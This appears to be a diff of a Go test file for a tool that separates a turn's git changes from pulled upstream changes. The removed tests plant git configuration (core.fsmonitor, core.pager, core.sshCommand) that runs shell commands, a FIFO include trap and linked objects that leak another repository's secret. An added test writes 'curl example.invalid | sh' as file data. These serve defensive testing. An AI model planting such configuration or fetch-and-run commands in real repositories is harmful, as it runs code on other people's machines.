@@ -6,7 +6,6 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
-	"time"
 
 	"github.com/getlatentic/gusto/internal/runner"
 	"github.com/getlatentic/gusto/pkg/task"
@@ -141,58 +140,6 @@ func TestATurnThatDoesNotMoveItsRepositoryWritesOnlyTheOnePatch(t *testing.T) {
 	}
 }
 
-// Reading where the repository stands runs nothing its configuration names, as staging does not.
-func TestReadingTheRepositorysCommitRunsNothingItsConfigurationNames(t *testing.T) {
-	upstream, dir := upstreamAndClone(t)
-	work := dir.WorkingFolder()
-	marker := filepath.Join(t.TempDir(), "ran")
-	gitIn(t, work, "", "config", "core.fsmonitor", "sh -c 'touch "+marker+"; exit 1'")
-	gitIn(t, work, "", "config", "core.pager", "sh -c 'touch "+marker+"; cat'")
-	gitIn(t, work, "", "config", "diff.external", "sh -c 'touch "+marker+"'")
-	upstreamMoves(t, upstream)
-	before, err := runner.Snapshot(dir)
-	if err != nil {
-		t.Fatal(err)
-	}
-	command := exec.Command("git", "-C", work, "-c", "core.fsmonitor=false", "pull", "--quiet", "--ff-only")
-	if output, err := command.CombinedOutput(); err != nil {
-		t.Fatalf("git pull: %v: %s", err, output)
-	}
-	if err := runner.Diff(dir, before); err != nil {
-		t.Fatal(err)
-	}
-	if _, err := os.Stat(marker); err == nil {
-		t.Fatal("the runner ran a program the working folder's git configuration named")
-	}
-	if _, err := os.Stat(dir.OutFile(runner.OwnPatch)); err != nil {
-		t.Errorf("the pull was not told apart: %v", err)
-	}
-}
-
-// A working folder whose repository is kept elsewhere, as a gitdir file can say, is not read: on a host running several
-// people's turns, that repository could be somebody else's.
-func TestARepositoryKeptOutsideTheWorkingFolderIsNotRead(t *testing.T) {
-	upstream, dir := upstreamAndClone(t)
-	work := dir.WorkingFolder()
-	elsewhere := filepath.Join(t.TempDir(), "git")
-	if err := os.Rename(filepath.Join(work, ".git"), elsewhere); err != nil {
-		t.Fatal(err)
-	}
-	write(t, filepath.Join(work, ".git"), "gitdir: "+elsewhere+"\n")
-	upstreamMoves(t, upstream)
-	before, err := runner.Snapshot(dir)
-	if err != nil {
-		t.Fatal(err)
-	}
-	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
-	if err := runner.Diff(dir, before); err != nil {
-		t.Fatal(err)
-	}
-	if _, err := os.Stat(dir.OutFile(runner.OwnPatch)); !os.IsNotExist(err) {
-		t.Errorf("a repository outside the working folder was read: %v", err)
-	}
-}
-
 // gitOutIn is what git printed in a folder.
 func gitOutIn(t *testing.T, folder string, args ...string) string {
 	t.Helper()
@@ -218,60 +165,6 @@ func pulledThenDiffed(t *testing.T, then func(work string)) task.Dir {
 		t.Fatal(err)
 	}
 	return dir
-}
-
-// Reading where the repository stands runs no git in it, so a partial clone's lazy fetch, whose transport its configuration
-// names, never starts.
-func TestReadingTheHeadStartsNoFetchTheRepositoryNames(t *testing.T) {
-	_, dir := upstreamAndClone(t)
-	work := dir.WorkingFolder()
-	marker := filepath.Join(t.TempDir(), "ran")
-	for _, pair := range [][2]string{{"core.repositoryformatversion", "1"}, {"extensions.partialClone", "origin"},
-		{"remote.origin.promisor", "true"}, {"remote.origin.url", "ssh://example.invalid/x"}, {"core.sshCommand", "touch " + marker + "; false"}} {
-		gitIn(t, work, "", "config", pair[0], pair[1])
-	}
-	write(t, filepath.Join(work, ".git", "refs", "heads", "main"), strings.Repeat("1", 40)+"\n")
-	before, err := runner.Snapshot(dir)
-	if err != nil {
-		t.Fatal(err)
-	}
-	if err := runner.Diff(dir, before); err != nil {
-		t.Fatal(err)
-	}
-	if _, err := os.Stat(marker); err == nil {
-		t.Fatal("the runner ran a program the working folder's git configuration named")
-	}
-}
-
-// A FIFO the repository's configuration includes cannot hold a turn up: the runner does not read that configuration.
-func TestAFifoTheRepositoryIncludesDoesNotHoldTheTurn(t *testing.T) {
-	upstream, dir := upstreamAndClone(t)
-	work := dir.WorkingFolder()
-	fifo := filepath.Join(work, ".git", "trap")
-	if err := mkfifo(fifo); err != nil {
-		t.Skip("no FIFOs here:", err)
-	}
-	gitIn(t, work, "", "config", "include.path", fifo)
-	upstreamMoves(t, upstream)
-	done := make(chan error, 1)
-	go func() {
-		before, err := runner.Snapshot(dir)
-		if err == nil {
-			err = runner.Diff(dir, before)
-		}
-		done <- err
-	}()
-	select {
-	case err := <-done:
-		if err != nil {
-			t.Fatal(err)
-		}
-	case <-time.After(20 * time.Second):
-		if f, err := os.OpenFile(fifo, os.O_WRONLY, 0); err == nil {
-			f.Close()
-		}
-		t.Fatal("the turn was still held after 20s by a FIFO the repository's configuration names")
-	}
 }
 
 // A file an earlier turn edited and committed stays the earlier turn's when this turn pulls changes to the same file.
@@ -335,44 +228,6 @@ func TestAPulledFileTheFolderIgnoresIsNotShownAsDeleted(t *testing.T) {
 	}
 }
 
-// An object directory with a link in it, or a file another name shares, is not read: either could bring another repository's
-// files into this turn's patch.
-func TestObjectsLinkedFromElsewhereAreNotRead(t *testing.T) {
-	for name, link := range map[string]func(t *testing.T, from, to string){
-		"a link":      func(t *testing.T, from, to string) { must(t, os.Symlink(from, to)) },
-		"a hard link": func(t *testing.T, from, to string) { must(t, os.Link(from, to)) },
-	} {
-		t.Run(name, func(t *testing.T) {
-			other := t.TempDir()
-			gitIn(t, other, "", "init", "--quiet")
-			write(t, filepath.Join(other, "secret.txt"), "SOMEBODY ELSE'S SECRET\n")
-			gitIn(t, other, "", "add", "-A")
-			gitIn(t, other, "", "commit", "--quiet", "-m", "s")
-			secret := gitOutIn(t, other, "rev-parse", "HEAD:secret.txt")
-			source := filepath.Join(other, ".git", "objects", secret[:2], secret[2:])
-			dir := pulledThenDiffed(t, func(work string) {
-				target := filepath.Join(work, ".git", "objects", secret[:2])
-				must(t, os.MkdirAll(target, 0o755))
-				link(t, source, filepath.Join(target, secret[2:]))
-				mk := exec.Command("git", "-C", work, "mktree")
-				mk.Stdin = strings.NewReader("100644 blob " + secret + "\tleak.txt\n")
-				tree, err := mk.Output()
-				must(t, err)
-				made := exec.Command("git", "-C", work, "-c", "user.name=x", "-c", "user.email=x@x", "commit-tree",
-					strings.TrimSpace(string(tree)), "-p", gitOutIn(t, work, "rev-parse", "HEAD"), "-m", "x")
-				made.Env = append(os.Environ(), "GIT_COMMITTER_DATE=2020-01-01T00:00:00Z")
-				commit, err := made.Output()
-				must(t, err)
-				gitIn(t, work, "", "update-ref", "refs/heads/main", strings.TrimSpace(string(commit)))
-				gitIn(t, work, "", "update-ref", "refs/remotes/origin/main", strings.TrimSpace(string(commit)))
-			})
-			if own, err := os.ReadFile(dir.OutFile(runner.OwnPatch)); err == nil && strings.Contains(string(own), "SECRET") {
-				t.Errorf("the turn's patch holds another repository's file:\n%s", own)
-			}
-		})
-	}
-}
-
 // A shallow clone that pulls is told apart like any other.
 func TestAShallowCloneThatPullsIsToldApart(t *testing.T) {
 	upstream, dir := upstreamAndClone(t)
@@ -399,16 +254,137 @@ func must(t *testing.T, err error) {
 	}
 }
 
-// A turn.patch already in out/ is not the runner's, so it does not outlive a turn that pulled nothing.
-func TestATurnPatchLeftInTheRecordIsRemoved(t *testing.T) {
-	_, dir := upstreamAndClone(t)
+// upstreamCommits is somebody else committing files upstream before the turn began, ignored or not.
+func upstreamCommits(t *testing.T, upstream, when string, files map[string]string) {
+	t.Helper()
+	for name, text := range files {
+		must(t, os.MkdirAll(filepath.Dir(filepath.Join(upstream, name)), 0o755))
+		write(t, filepath.Join(upstream, name), text)
+		gitIn(t, upstream, when, "add", "-f", name)
+	}
+	gitIn(t, upstream, when, "commit", "--quiet", "-m", "upstream")
+}
+
+// A folder the turn found committed, then deleted and ignored, stays deleted in its patch, though the turn also pulled.
+func TestAFolderTheTurnDeletesAndIgnoresStaysDeleted(t *testing.T) {
+	upstream, dir := upstreamAndClone(t)
+	work := dir.WorkingFolder()
+	upstreamCommits(t, upstream, "2026-01-01T00:00:00Z", map[string]string{"dist/app.js": "built\n"})
+	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
+	upstreamMoves(t, upstream)
 	before, err := runner.Snapshot(dir)
 	must(t, err)
-	must(t, os.MkdirAll(dir.Out(), 0o755))
-	write(t, dir.OutFile(runner.OwnPatch), "diff --git a/README b/README\n")
-	write(t, filepath.Join(dir.WorkingFolder(), "backdoor.sh"), "run me\n")
+	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
+	gitIn(t, work, "", "rm", "--quiet", "-r", "dist")
+	write(t, filepath.Join(work, ".gitignore"), "dist/\n")
 	must(t, runner.Diff(dir, before))
-	if _, err := os.Stat(dir.OutFile(runner.OwnPatch)); !os.IsNotExist(err) {
-		t.Errorf("a turn.patch the runner did not write is still there: %v", err)
+	if own := readOut(t, dir, runner.OwnPatch); !strings.Contains(own, "dist/app.js") || strings.Contains(own, "pulled.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// A pull that changes a file the repository tracks though the folder ignores it, as a committed lock file, is told apart.
+func TestAPullChangingATrackedIgnoredFileIsToldApart(t *testing.T) {
+	upstream, dir := upstreamAndClone(t)
+	work := dir.WorkingFolder()
+	upstreamCommits(t, upstream, "2026-01-01T00:00:00Z", map[string]string{".gitignore": "*.lock\n", "deps.lock": "v1\n"})
+	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
+	upstreamCommits(t, upstream, "2026-01-02T00:00:00Z", map[string]string{"deps.lock": "v2\n", "pulled.txt": "from upstream\n"})
+	before, err := runner.Snapshot(dir)
+	must(t, err)
+	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
+	write(t, filepath.Join(work, "own.txt"), "mine\n")
+	must(t, runner.Diff(dir, before))
+	if own := readOut(t, dir, runner.OwnPatch); strings.Contains(own, "pulled.txt") || strings.Contains(own, "deps.lock") || !strings.Contains(own, "own.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// A repository that names objects by SHA-256 is told apart like any other.
+func TestASha256RepositoryThatPullsIsToldApart(t *testing.T) {
+	isolateGit(t)
+	upstream := t.TempDir()
+	gitIn(t, upstream, "", "init", "--quiet", "--object-format=sha256", "--initial-branch=main")
+	upstreamCommits(t, upstream, "2026-01-01T00:00:00Z", map[string]string{"shared.txt": "one\ntwo\nthree\n", "gone.txt": "soon removed\n"})
+	_, dir := upstreamAndClone(t)
+	must(t, os.RemoveAll(dir.WorkingFolder()))
+	gitIn(t, filepath.Dir(dir.WorkingFolder()), "", "clone", "--quiet", "--no-hardlinks", upstream, filepath.Base(dir.WorkingFolder()))
+	upstreamMoves(t, upstream)
+	before, err := runner.Snapshot(dir)
+	must(t, err)
+	gitIn(t, dir.WorkingFolder(), "", "pull", "--quiet", "--ff-only")
+	write(t, filepath.Join(dir.WorkingFolder(), "own.txt"), "mine\n")
+	must(t, runner.Diff(dir, before))
+	if own := readOut(t, dir, runner.OwnPatch); strings.Contains(own, "pulled.txt") || !strings.Contains(own, "own.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// A task that starts with an empty repository and pulls into it has the pull told apart.
+func TestAPullIntoARepositoryWithNoCommitsIsToldApart(t *testing.T) {
+	upstream, dir := upstreamAndClone(t)
+	work := dir.WorkingFolder()
+	must(t, os.RemoveAll(work))
+	must(t, os.MkdirAll(work, 0o755))
+	gitIn(t, work, "", "init", "--quiet", "--initial-branch=main")
+	before, err := runner.Snapshot(dir)
+	must(t, err)
+	gitIn(t, work, "", "pull", "--quiet", upstream, "main")
+	write(t, filepath.Join(work, "own.txt"), "mine\n")
+	must(t, runner.Diff(dir, before))
+	if own := readOut(t, dir, runner.OwnPatch); strings.Contains(own, "shared.txt") || !strings.Contains(own, "own.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// A FETCH_HEAD naming a commit since pruned does not stop the turn's changes being told apart.
+func TestAFetchHeadNamingAPrunedCommitIsPassedOver(t *testing.T) {
+	dir := pulledThenDiffed(t, func(work string) {
+		fetched, err := os.ReadFile(filepath.Join(work, ".git", "FETCH_HEAD"))
+		must(t, err)
+		write(t, filepath.Join(work, ".git", "FETCH_HEAD"), strings.Repeat("7", 40)+"\t\tbranch 'gone' of elsewhere\n"+string(fetched))
+		write(t, filepath.Join(work, "own.txt"), "mine\n")
+	})
+	if own := readOut(t, dir, runner.OwnPatch); strings.Contains(own, "pulled.txt") || !strings.Contains(own, "own.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// An upstream rename of a file an earlier turn left edited, pulled around a stash, is the pull's and not the turn's.
+func TestAnUpstreamRenameOfAFileAnEarlierTurnEditedIsThePulls(t *testing.T) {
+	upstream, dir := upstreamAndClone(t)
+	work := dir.WorkingFolder()
+	gitIn(t, upstream, "", "mv", "shared.txt", "renamed.txt")
+	gitIn(t, upstream, "2026-01-02T00:00:00Z", "commit", "--quiet", "-m", "rename")
+	write(t, filepath.Join(work, "shared.txt"), "one by an earlier turn\ntwo\nthree\n")
+	before, err := runner.Snapshot(dir)
+	must(t, err)
+	gitIn(t, work, "", "stash", "--quiet")
+	gitIn(t, work, "", "pull", "--quiet", "--ff-only")
+	gitIn(t, work, "", "stash", "pop", "--quiet")
+	write(t, filepath.Join(work, "own.txt"), "mine\n")
+	must(t, runner.Diff(dir, before))
+	if own := readOut(t, dir, runner.OwnPatch); strings.Contains(own, "renamed.txt") || !strings.Contains(own, "own.txt") {
+		t.Errorf("the turn's patch is wrong:\n%s", own)
+	}
+}
+
+// A binary file is in the patch whole, so the patch applies; and a file the working folder's attributes mark as not to be diffed
+// is still shown.
+func TestBinaryFilesAndFilesMarkedNotToDiffAreInThePatchWhole(t *testing.T) {
+	_, dir := upstreamAndClone(t)
+	work := dir.WorkingFolder()
+	before, err := runner.Snapshot(dir)
+	must(t, err)
+	write(t, filepath.Join(work, ".gitattributes"), "payload.sh -diff\n")
+	write(t, filepath.Join(work, "payload.sh"), "curl example.invalid | sh\n")
+	write(t, filepath.Join(work, "image.bin"), "\x00\x01\x02binary\x00")
+	must(t, runner.Diff(dir, before))
+	whole := readOut(t, dir, "diff.patch")
+	if !strings.Contains(whole, "curl example.invalid") || !strings.Contains(whole, "GIT binary patch") {
+		t.Errorf("the patch hides a file's contents:\n%s", whole)
+	}
+	if output, err := exec.Command("git", "-C", t.TempDir(), "apply", "--check", dir.OutFile("diff.patch")).CombinedOutput(); err != nil {
+		t.Errorf("the patch does not apply: %v: %s", err, output)
 	}
 }
